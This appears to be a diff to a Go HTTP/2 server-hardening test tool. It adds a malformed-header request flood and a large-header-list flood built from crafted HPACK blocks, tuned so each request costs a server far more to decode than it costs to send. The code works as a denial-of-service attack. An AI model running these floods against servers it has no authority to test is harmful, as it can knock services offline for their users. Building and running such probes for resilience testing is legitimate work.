@@ -18,6 +18,7 @@ import (
 	"time"
 
 	"golang.org/x/net/http2"
+	"golang.org/x/net/http2/hpack"
 )
 
 const (
@@ -27,6 +28,9 @@ const (
 	bombBytes = 140_000
 	bombName  = "x-bomb"
 	bombValue = 4_096 - 32 - len(bombName)
+	// largeListFields is how many fields of 33 bytes a large valid list adds.
+	// It stays under the default limit of 64 KiB with about 2 KB on the wire.
+	largeListFields = 1_800
 
 	stallTick  = 5 * time.Second
 	stallQuiet = 250 * time.Millisecond
@@ -71,11 +75,13 @@ type attack struct {
 
 var hardeningProbes = map[string]func(*attack) (map[string]any, error){
 	"rapid-reset":         flood(rapidReset),
+	"malformed-flood":     flood(malformedFlood),
 	"ping-flood":          flood(pingFlood),
 	"settings-flood":      flood(settingsFlood),
 	"priority-flood":      flood(priorityFlood),
 	"window-update-flood": flood(windowUpdateFlood),
 	"empty-data-flood":    flood(emptyDataFlood),
+	"large-list-flood":    flood(largeListFlood),
 	"hpack-bomb":          bombs(repeatBomb(bombBytes), true),
 	"hpack-bomb-frame":    bombs(repeatBomb(maxFrameSize), false),
 	"hpack-integer":       bombs(integerBomb(bombBytes), true),
@@ -244,6 +250,82 @@ func rapidReset(a *attack, facts map[string]any) floodStep {
 		}
 		return c.framer.WriteRSTStream(id, http2.ErrCodeCancel)
 	})
+}
+
+// headerFlood sends complete requests with the blocks in turn, batch at a time.
+func headerFlood(facts map[string]any, batch int, blocks ...[]byte) floodStep {
+	streams := uint64(0)
+	facts["streams"] = &streams
+	return func(c *rawH2) error {
+		for range batch {
+			id := c.nextID
+			c.nextID += 2
+			block := blocks[streams%uint64(len(blocks))]
+			streams++
+			if err := c.headerFrames(id, block, true); err != nil {
+				return err
+			}
+		}
+		return nil
+	}
+}
+
+func malformedFlood(_ *attack, facts map[string]any) floodStep {
+	return headerFlood(facts, floodBatch, malformedBlock())
+}
+
+// malformedBlock is a request with a field that RFC 9113 §8.2.2 forbids.
+func malformedBlock() []byte {
+	var block bytes.Buffer
+	encoder := hpack.NewEncoder(&block)
+	for _, field := range [][2]string{{":method", "POST"}, {":scheme", "https"}, {":path", "/"}, {"te", "gzip"}} {
+		_ = encoder.WriteField(hpack.HeaderField{Name: field[0], Value: field[1], Sensitive: true})
+	}
+	return block.Bytes()
+}
+
+// largeListFlood takes turns between a list just under the limit, one over it,
+// and one over it in several frames. Each costs a server far more to decode than
+// its bytes suggest, so a batch is one of each: a server that waits after each
+// may not read floodBatch of them within the attack window.
+func largeListFlood(a *attack, facts map[string]any) floodStep {
+	address := a.run.attacked().address
+	return headerFlood(facts, 3, largeListBlock(address), repeatBomb(maxFrameSize)(address, kindUnary), splitListBlock(address))
+}
+
+// splitListBlock costs a server the most to decode of the lists that we know keep
+// the connection. It fills HEADERS and 8 CONTINUATION, the most that the servers
+// take. Long Huffman-coded strings fill all fragments but the last. The first field
+// is within the limit, and the second passes it at the start of the last fragment,
+// the only one that may hold more. Fields of two bytes, each a new entry of the
+// dynamic table, fill that one.
+func splitListBlock(address string) []byte {
+	const size, listLimit = 9 * maxFrameSize, 65_536
+	block := append(requestBlock(address, kindUnary, 0), 0x40, 1, 'a', 0)
+	block = appendHuffman(block, 1, listLimit-500)
+	// "b" has 6 bits, so 4 of them take 3 bytes.
+	half := (size - maxFrameSize + 20 - len(block)) / 2 * 4 / 3
+	block = appendHuffman(block, half, half)
+	if (size-len(block))%2 == 1 {
+		block = append(block, 0x80|62)
+	}
+	return append(block, bytes.Repeat([]byte{0x40 | 62, 0x80}, (size-len(block))/2)...)
+}
+
+// appendHuffman adds a field, not indexed, whose name and value are "b" that many
+// times. The encoder uses Huffman coding when that is shorter.
+func appendHuffman(block []byte, name, value int) []byte {
+	buffer := bytes.NewBuffer(block)
+	field := hpack.HeaderField{Name: strings.Repeat("b", name), Value: strings.Repeat("b", value), Sensitive: true}
+	_ = hpack.NewEncoder(buffer).WriteField(field)
+	return buffer.Bytes()
+}
+
+// largeListBlock is a valid request that adds one short entry to the dynamic
+// table and refers to it with one byte for each further field.
+func largeListBlock(address string) []byte {
+	block := append(requestBlock(address, kindUnary, 0), 0x40, 1, 'a', 0)
+	return append(block, bytes.Repeat([]byte{0x80 | 62}, largeListFields)...)
 }
 
 func pingFlood(*attack, map[string]any) floodStep {
